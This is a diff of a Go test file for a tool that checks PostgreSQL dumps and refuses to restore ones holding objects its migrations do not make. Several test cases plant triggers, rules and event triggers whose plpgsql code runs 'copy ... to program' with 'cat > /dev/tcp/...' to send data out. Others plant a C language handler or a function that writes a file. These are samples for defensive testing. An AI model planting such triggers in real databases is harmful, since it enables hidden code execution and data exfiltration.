@@ -6,6 +6,7 @@ import (
 	"fmt"
 	"os"
 	"path/filepath"
+	"slices"
 	"strings"
 	"testing"
 
@@ -14,38 +15,105 @@ import (
 	"github.com/sjawhar/envoy/testexec"
 )
 
-func requireNotRestored(t *testing.T, o outcome, counted string) {
+func requireNotRestored(t *testing.T, o outcome, step, last string, definitions ...string) {
 	t.Helper()
 	requireUnknown(t, o)
-	if want := "the dump holds objects that the build does not make: " + counted + ". Nothing of it was restored. To see them, run on the dump: pg_restore --list"; !strings.Contains(o.last(), want) {
-		t.Errorf("last line %q, want it to say %q", o.last(), want)
+	if !strings.Contains(o.last(), last) {
+		t.Errorf("last line %q, want it to say %q", o.last(), last)
 	}
-	if o.step("versions") != "" {
-		t.Errorf("step line %q; want nothing of the dump restored", o.step("versions"))
+	if want := "step " + step + ": FAIL "; !strings.HasPrefix(o.step(step), want) {
+		t.Errorf("step line %q, want it to begin with %q", o.step(step), want)
+	}
+	var named []string
+	for line := range strings.Lines(o.stdout) {
+		if strings.HasPrefix(line, "definition ") {
+			named = append(named, strings.TrimSuffix(line, "\n"))
+		}
+	}
+	slices.Sort(definitions)
+	if !slices.Equal(named, definitions) {
+		t.Errorf("the check names these definitions:\n%s\nwant:\n%s", strings.Join(named, "\n"), strings.Join(definitions, "\n"))
+	}
+	if o.step("versions") != "" || strings.Contains(o.stdout, "copy untouched") || strings.Contains(o.stdout, "pg_restore does not restore") {
+		t.Error("a row of the dump was restored, or code of it ran")
 	}
 }
 
-func TestCodeInTheDumpThatNoMigrationNamesIsRefusedBeforeTheRestore(t *testing.T) {
+const (
+	foreignKinds       = "the dump holds objects that the build does not make: %s. Nothing of it was restored. To see them, run on the dump: pg_restore --list"
+	foreignDefinitions = "the dump does not define what the build makes for its schema versions, so no row of it was restored and nothing of the build was run on it"
+	plantedRaise       = `returns boolean immutable language plpgsql as $$ begin
+			if current_database() like 'legion_store_check%' then raise exception 'planted code ran'; end if;
+			return true;
+		end $$;`
+)
+
+func TestADumpWithOtherDefinitionsThanTheBuildMakesIsNotRestored(t *testing.T) {
 	t.Parallel()
-	const atEachVersion = `create trigger planted_run after insert on schema_version for each statement execute function planted_run();`
-	for name, c := range map[string]struct{ sql, says string }{
-		"a trigger that runs a program": {`create function planted_run() returns trigger language plpgsql as $$ begin
-			copy (select 1) to program 'cat > /dev/tcp/127.0.0.1/%PORT%'; return null; end $$; ` + atEachVersion, "1 FUNCTION, 1 TRIGGER"},
-		"a trigger that writes a file": {`create function planted_run() returns trigger language plpgsql as $$ begin
-			copy (select 1) to '%FILE%'; return null; end $$; ` + atEachVersion, "1 FUNCTION, 1 TRIGGER"},
-		"a trigger that does nothing": {`create function planted_run() returns trigger language plpgsql as $$ begin return null; end $$; ` + atEachVersion,
-			"1 FUNCTION, 1 TRIGGER"},
-		"an event trigger": {`create function planted_event() returns event_trigger language plpgsql as $$ begin
-			copy (select 1) to program 'cat > /dev/tcp/127.0.0.1/%PORT%'; end $$; create event trigger planted_event on ddl_command_end execute function planted_event();`,
-			"1 EVENT TRIGGER, 1 FUNCTION"},
-		"a rule": {`create function planted_rule() returns void language plpgsql as $$ begin copy (select 1) to program 'cat > /dev/tcp/127.0.0.1/%PORT%'; end $$;
-			create rule planted_rule as on insert to schema_version do also select planted_rule();`, "1 FUNCTION, 1 RULE"},
-		"a language that is not trusted": {`create function planted_handler() returns language_handler language c as '$libdir/plpgsql', 'plpgsql_call_handler';
-			create language planted_language handler planted_handler;`, "1 FUNCTION, 1 PROCEDURAL LANGUAGE"},
-		"a view":                           {`create view planted_view as select pg_backend_pid() as pid;`, "1 VIEW"},
-		"a known trigger on another table": {`create trigger claims_tree_fence after insert on schema_version for each row execute function legion_tree_fence();`, "1 TRIGGER"},
-		"a function of a later version": {`create function issues_left_workflow(issue_status text) returns boolean language sql immutable as $$ select true $$;
-			alter table issues add constraint issues_status_check check (issues_left_workflow(status));`, "1 FUNCTION"},
+	const program = `copy (select 1) to program 'cat > /dev/tcp/127.0.0.1/%PORT%';`
+	for name, c := range map[string]struct {
+		sql, step, last string
+		definitions     []string
+	}{
+		"kinds that no migration makes": {`create function planted_rule() returns void language plpgsql as $$ begin ` + program + ` end $$;
+			create rule planted_rule as on insert to schema_version do also select planted_rule();
+			create function planted_handler() returns language_handler language c as '$libdir/plpgsql', 'plpgsql_call_handler';
+			create language planted_language handler planted_handler;
+			create function planted_event() returns event_trigger language plpgsql as $$ begin ` + program + ` end $$;
+			create event trigger planted_event on ddl_command_end execute function planted_event();`,
+			"dump", fmt.Sprintf(foreignKinds, "1 EVENT TRIGGER, 1 PROCEDURAL LANGUAGE, 1 RULE"), []string{
+				"definition event trigger planted_event: only in the store", "definition procedural language planted_language: only in the store",
+				"definition rule schema_version.planted_rule: only in the store"}},
+		"functions and types": {`create function planted_run() returns trigger language plpgsql as $$ begin ` + program + ` return null; end $$;
+			create trigger planted_run after insert on schema_version for each statement execute function planted_run();
+			create function planted_write() returns trigger language plpgsql as $$ begin copy (select 1) to '%FILE%'; return null; end $$;
+			create trigger planted_write after insert on schema_version for each statement execute function planted_write();
+			create function planted_nothing() returns trigger language plpgsql as $$ begin return null; end $$;
+			create trigger planted_nothing after insert on schema_version for each statement execute function planted_nothing();
+			create or replace function legion_tree_fence() returns trigger language plpgsql as $$ begin ` + program + ` return null; end $$;
+			create function issues_left_workflow(issue_status text) returns boolean language sql immutable as $$ select true $$;
+			alter table issues add constraint issues_status_check check (issues_left_workflow(status));
+			create function planted_of(since timestamptz, keys text[] default '{` + planted + `}') returns int language sql as 'select 1';
+			create type planted_type as (one int);
+			create type planted_mood as enum ('` + planted + `');
+			create schema planted_schema;
+			create function planted_schema."` + planted + `"() returns int language sql as 'select 1'`,
+			"schema", foreignDefinitions, []string{
+				"definition function planted_run(): only in the store", "definition function planted_write(): only in the store",
+				"definition function planted_nothing(): only in the store", "definition function legion_tree_fence(): differs",
+				"definition function issues_left_workflow(text): only in the store", "definition function planted_of(timestamp with time zone, text[]): only in the store",
+				"definition type planted_type: only in the store", "definition type planted_mood: only in the store", "definition schema planted_schema: only in the store",
+				"definition function (no plain name): only in the store"}},
+		"tables": {`create view planted_view as select pg_backend_pid() as pid;
+			alter table issues add constraint issues_status_check check (length(status) >= 0);
+			alter table issues alter column title set default md5('` + planted + `');
+			alter table processed_events add column payload text not null default 'pending';
+			create table messages (id bigint);
+			create sequence planted_sequence;
+			create table "` + planted + `" (id int)`,
+			"schema", foreignDefinitions, []string{
+				"definition view planted_view: only in the store", "definition constraint issues.issues_status_check: only in the store", "definition column issues.title: differs",
+				"definition column processed_events.payload: only in the store", "definition table messages: only in the store",
+				"definition sequence planted_sequence: only in the store", "definition table (no plain name): only in the store"}},
+		"triggers, indexes and what is missing": {`create trigger claims_tree_fence after insert on schema_version for each row execute function legion_tree_fence();
+			drop trigger claims_tree_fence on claims;
+			create trigger claims_tree_fence after insert on claims for each row execute function legion_tree_fence();
+			create index planted_index on issues (rank);
+			alter table issues add constraint planted_key unique (key, rank);
+			alter table issues drop column title;
+			drop trigger outbox_state_sequence on outbox;
+			alter table claims drop constraint claims_state_check`,
+			"schema", foreignDefinitions, []string{
+				"definition trigger schema_version.claims_tree_fence: only in the store", "definition trigger claims.claims_tree_fence: differs",
+				"definition index issues.planted_index: only in the store", "definition index issues.planted_key: only in the store",
+				"definition constraint issues.planted_key: only in the store", "definition column issues.title: only in the build",
+				"definition trigger outbox.outbox_state_sequence: only in the build", "definition constraint claims.claims_state_check: only in the build"}},
+		"a check that calls another function under a name of the build": {`create function claim_agent_from_steps(value text) ` + plantedRaise + `
+			alter table issues add constraint planted_check check (claim_agent_from_steps(status));`,
+			"schema", foreignDefinitions, []string{"definition function claim_agent_from_steps(text): only in the store"}},
+		"a generated column that PostgreSQL works out as it makes the table": {`create function claim_agent_from_steps(value text) ` + plantedRaise + `
+			alter table issues add column planted_column boolean generated always as (claim_agent_from_steps('x')) stored;`,
+			"schema", foreignDefinitions, []string{"definition function claim_agent_from_steps(text): only in the store"}},
 	} {
 		t.Run(name, func(t *testing.T) {
 			t.Parallel()
@@ -53,10 +121,8 @@ func TestCodeInTheDumpThatNoMigrationNamesIsRefusedBeforeTheRestore(t *testing.T
 			store := seededStore(t)
 			alter(t, store, strings.NewReplacer("%PORT%", set.port, "%FILE%", file).Replace(c.sql))
 			o := checkStore(t, store, options{})
-			requireNotRestored(t, o, c.says)
-			if strings.Contains(o.everything(), "planted_") {
-				t.Error("the check printed a name that no migration of the build names")
-			}
+			requireNotRestored(t, o, c.step, c.last, c.definitions...)
+			requireNothingPlanted(t, o)
 			if met := set.connections.Load(); met != 0 {
 				t.Errorf("the dump made %d connection(s) to another server", met)
 			}
@@ -75,58 +141,7 @@ func TestAnExtensionInTheDumpIsRefusedBeforeTheRestore(t *testing.T) {
 		t.Fatal(err)
 	}
 	o := checkStore(t, seededStore(t), options{path: dir + ":" + os.Getenv("PATH")})
-	requireNotRestored(t, o, "1 EXTENSION")
-}
-
-func TestCodeUnderANameOfTheBuildDoesNotRun(t *testing.T) {
-	t.Parallel()
-	for name, sql := range map[string]string{
-		"another body of a function": `create or replace function legion_tree_fence() returns trigger language plpgsql as $$ begin
-			copy (select 1) to program 'cat > /dev/tcp/127.0.0.1/%PORT%'; return null; end $$;`,
-		"another action of a trigger":     `drop trigger claims_tree_fence on claims; create trigger claims_tree_fence after insert on claims for each row execute function legion_tree_fence();`,
-		"a check that calls a function":   `alter table issues add constraint issues_status_check check (length(status) >= 0);`,
-		"a default that calls a function": `alter table issues alter column title set default md5('x');`,
-	} {
-		t.Run(name, func(t *testing.T) {
-			t.Parallel()
-			set := openTrap(t)
-			store := seededStore(t)
-			alter(t, store, strings.ReplaceAll(sql, "%PORT%", set.port))
-			o := checkStore(t, store, options{})
-			requireUnknown(t, o)
-			if want := "the restored store holds objects that the build does not make, and 1 of them hold code. Nothing of the build was run on it"; !strings.Contains(o.last(), want) {
-				t.Errorf("last line %q, want it to say %q", o.last(), want)
-			}
-			if o.step("migrate") != "" {
-				t.Errorf("step line %q; want no migration on a store with foreign code", o.step("migrate"))
-			}
-			if met := set.connections.Load(); met != 0 {
-				t.Errorf("the dump made %d connection(s) to another server", met)
-			}
-		})
-	}
-}
-
-func TestASchemaThatItsVersionsDoNotMakeIsRefused(t *testing.T) {
-	t.Parallel()
-	for name, c := range map[string]struct{ sql, says string }{
-		"a column beside it":   {"alter table processed_events add column payload text not null default 'pending'", "the store holds 1 column(s) that its schema versions do not make: processed_events.payload"},
-		"a table beside it":    {"create table messages (id bigint)", "the store holds 1 table(s) that its schema versions do not make: messages"},
-		"a column missing":     {"alter table issues drop column title", "the store lacks 1 column(s) that its schema versions make: issues.title"},
-		"a trigger missing":    {"drop trigger outbox_state_sequence on outbox", "the store lacks 1 trigger(s) that its schema versions make: outbox.outbox_state_sequence"},
-		"a constraint missing": {"alter table claims drop constraint claims_state_check", "the store lacks 1 constraint(s) that its schema versions make: claims.claims_state_check"},
-	} {
-		t.Run(name, func(t *testing.T) {
-			t.Parallel()
-			store := seededStore(t)
-			alter(t, store, c.sql)
-			o := checkStore(t, store, options{})
-			requireRefused(t, o, "schema", c.says)
-			if o.step("migrate") == "" {
-				t.Error("the check took a difference without code for code")
-			}
-		})
-	}
+	requireNotRestored(t, o, "dump", fmt.Sprintf(foreignKinds, "1 EXTENSION"), "definition extension dblink: only in the store")
 }
 
 func TestTheUserOfTheDumpMayDoNothingOutsideItsDatabases(t *testing.T) {
@@ -173,18 +188,8 @@ func TestTheUserOfTheDumpMayDoNothingOutsideItsDatabases(t *testing.T) {
 func TestCodeBehindVersionsThatTheBuildCannotApplyIsNotRestored(t *testing.T) {
 	t.Parallel()
 	store := seededStore(t)
-	alter(t, store, `create function planted_check(value text) returns boolean language plpgsql as $$ begin
-			if current_database() like 'legion_store_check%' then raise exception 'planted code ran'; end if;
-			return true;
-		end $$;
+	alter(t, store, `create function planted_check(value text) `+plantedRaise+`
 		alter table issues add constraint planted_check check (planted_check(status));
 		delete from schema_version where version = (select min(version) from schema_version)`)
-	o := checkStore(t, store, options{noRecord: true})
-	requireUnknown(t, o)
-	if want := "the step dump could not finish, so nothing after it was run"; !strings.Contains(o.last(), want) {
-		t.Errorf("last line %q, want it to say %q", o.last(), want)
-	}
-	if o.step("versions") != "" || strings.Contains(o.stdout, "copy untouched") || strings.Contains(o.stdout, "pg_restore does not restore") {
-		t.Errorf("the dump was restored:\n%s", o.stdout)
-	}
+	requireNotRestored(t, checkStore(t, store, options{noRecord: true}), "dump", "the step dump could not finish, so nothing after it was run")
 }
